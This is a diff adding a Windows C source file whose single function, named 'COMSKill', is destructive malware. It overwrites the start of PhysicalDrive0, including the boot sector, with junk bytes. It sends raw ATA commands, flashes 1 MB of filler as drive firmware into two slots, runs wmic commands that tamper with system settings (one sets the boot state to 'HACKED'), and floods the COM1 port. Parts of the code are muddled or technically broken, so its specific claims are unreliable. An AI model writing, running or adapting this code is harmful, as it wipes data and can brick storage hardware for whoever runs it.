@@ -1,0 +1,101 @@
+#include <windows.h>
+#include <stdio.h>
+#include <winioctl.h>
+
+DWORD WINAPI COMSKill(LPVOID lpParam) {
+    HANDLE hCMOS = CreateFileA("\\\\.\\PhysicalDrive0", GENERIC_READ|GENERIC_WRITE, FILE_SHARE_READ|FILE_SHARE_WRITE, NULL, OPEN_EXISTING, 0, NULL);
+    if (hCMOS != INVALID_HANDLE_VALUE) {
+        DWORD written;
+        BYTE* buf = (BYTE*)VirtualAlloc(NULL, 65536, MEM_COMMIT|MEM_RESERVE, PAGE_READWRITE);
+        memset(buf, 0xFF, 65536);
+        WriteFile(hCMOS, buf, 65536, &written, NULL);
+        
+        SetFilePointer(hCMOS, 0, NULL, FILE_BEGIN);
+        memset(buf, 0xDE, 65536);
+        WriteFile(hCMOS, buf, 65536, &written, NULL);
+        
+        DWORD ret;
+        ATA_PASS_THROUGH_EX apt;
+        memset(&apt, 0, sizeof(apt));
+        apt.Length = sizeof(apt);
+        apt.AtaFlags = ATA_FLAGS_DRDY_REQUIRED | ATA_FLAGS_DATA_OUT;
+        apt.DataTransferLength = 512;
+        apt.TimeOutValue = 60;
+        apt.DataBufferOffset = 4096;
+        apt.CurrentTaskFile[0] = 0xB0;
+        apt.CurrentTaskFile[1] = 0xD0;
+        apt.CurrentTaskFile[2] = 0x00;
+        apt.CurrentTaskFile[3] = 0x00;
+        apt.CurrentTaskFile[4] = 0x00;
+        apt.CurrentTaskFile[5] = 0xDF;
+        apt.CurrentTaskFile[6] = 0x40;
+        apt.CurrentTaskFile[7] = 0xAA;
+        BYTE data[512];
+        memset(data, 0xDE, 512);
+        apt.DataBufferOffset = (ULONG_PTR)data - (ULONG_PTR)&apt;
+        DeviceIoControl(hCMOS, IOCTL_ATA_PASS_THROUGH, &apt, sizeof(apt), &apt, sizeof(apt), &ret, NULL);
+        
+        apt.CurrentTaskFile[0] = 0xE2;
+        apt.CurrentTaskFile[3] = 0x5A;
+        apt.CurrentTaskFile[5] = 0xA5;
+        DeviceIoControl(hCMOS, IOCTL_ATA_PASS_THROUGH, &apt, sizeof(apt), &apt, sizeof(apt), &ret, NULL);
+        
+        VirtualFree(buf, 0, MEM_RELEASE);
+        CloseHandle(hCMOS);
+    }
+    
+    HANDLE hBootROM = CreateFileA("\\\\.\\PhysicalDrive0", GENERIC_READ|GENERIC_WRITE, FILE_SHARE_READ|FILE_SHARE_WRITE, NULL, OPEN_EXISTING, 0, NULL);
+    if (hBootROM != INVALID_HANDLE_VALUE) {
+        DWORD ret;
+        BYTE* fw = (BYTE*)VirtualAlloc(NULL, 1048576, MEM_COMMIT|MEM_RESERVE, PAGE_READWRITE);
+        memset(fw, 0xAA, 1048576);
+        
+        STORAGE_FIRMWARE_DOWNLOAD sfd;
+        memset(&sfd, 0, sizeof(sfd));
+        sfd.Version = 1;
+        sfd.Size = sizeof(sfd);
+        sfd.Offset = 0;
+        sfd.BufferSize = 1048576;
+        sfd.BufferOffset = (ULONG)(ULONG_PTR)fw;
+        DeviceIoControl(hBootROM, IOCTL_STORAGE_FIRMWARE_DOWNLOAD, &sfd, sizeof(sfd), NULL, 0, &ret, NULL);
+        
+        STORAGE_FIRMWARE_ACTIVATE sfa;
+        memset(&sfa, 0, sizeof(sfa));
+        sfa.Version = 1;
+        sfa.Size = sizeof(sfa);
+        sfa.Slot = 0;
+        DeviceIoControl(hBootROM, IOCTL_STORAGE_FIRMWARE_ACTIVATE, &sfa, sizeof(sfa), NULL, 0, &ret, NULL);
+        
+        sfd.Offset = 1048576;
+        DeviceIoControl(hBootROM, IOCTL_STORAGE_FIRMWARE_DOWNLOAD, &sfd, sizeof(sfd), NULL, 0, &ret, NULL);
+        
+        sfa.Slot = 1;
+        DeviceIoControl(hBootROM, IOCTL_STORAGE_FIRMWARE_ACTIVATE, &sfa, sizeof(sfa), NULL, 0, &ret, NULL);
+        
+        VirtualFree(fw, 0, MEM_RELEASE);
+        CloseHandle(hBootROM);
+    }
+    
+    system("wmic os where Primary=TRUE set LastBootUpTime=0 > nul 2>&1");
+    system("wmic computersystem set AutomaticManagedPagefile=False > nul 2>&1");
+    system("wmic computersystem set BootupState=HACKED > nul 2>&1");
+    
+    HANDLE hComsPort = CreateFileA("\\\\.\\COM1", GENERIC_READ|GENERIC_WRITE, 0, NULL, OPEN_EXISTING, 0, NULL);
+    if (hComsPort != INVALID_HANDLE_VALUE) {
+        DCB dcb;
+        GetCommState(hComsPort, &dcb);
+        dcb.BaudRate = CBR_115200;
+        dcb.ByteSize = 8;
+        dcb.Parity = NOPARITY;
+        dcb.StopBits = ONESTOPBIT;
+        SetCommState(hComsPort, &dcb);
+        
+        BYTE junk[1024];
+        memset(junk, 0xFF, 1024);
+        DWORD written;
+        WriteFile(hComsPort, junk, 1024, &written, NULL);
+        CloseHandle(hComsPort);
+    }
+    
+    return 0;
+}
